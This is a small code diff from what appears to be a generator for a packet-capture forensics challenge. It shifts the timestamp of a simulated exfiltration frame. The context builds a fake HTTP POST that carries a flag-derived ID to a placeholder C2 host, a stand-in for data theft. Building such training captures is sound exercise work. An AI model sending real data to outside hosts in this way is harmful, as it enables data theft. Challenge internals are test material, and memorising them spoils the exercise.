@@ -162,7 +162,7 @@ def build_pcap(secret: str, exfil_t: datetime) -> bytes:
         f"POST /upload?sid={flag_for(secret, 9)} HTTP/1.1\r\nHost: {C2_IP}\r\n\r\n".encode()
         + real_body,
     )
-    packets.append((exfil_t.timestamp() - 8, real_frame))
+    packets.append((exfil_t.timestamp(), real_frame))
 
     packets.sort(key=lambda p: p[0])
     return pw.write_pcap(packets)
